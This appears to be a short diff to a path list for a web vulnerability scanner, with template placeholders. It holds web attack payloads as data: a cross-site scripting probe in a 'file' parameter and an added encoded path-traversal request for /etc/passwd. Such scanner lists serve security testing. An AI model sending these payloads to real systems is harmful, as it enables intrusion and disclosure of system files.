@@ -80,3 +80,5 @@
 /?file=__new__{{randstr}}%27-alert(document.domain)-%27
 /info
 /web/info.html
+/{{rand_base(8)}}
+/{{proxy}}/..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd
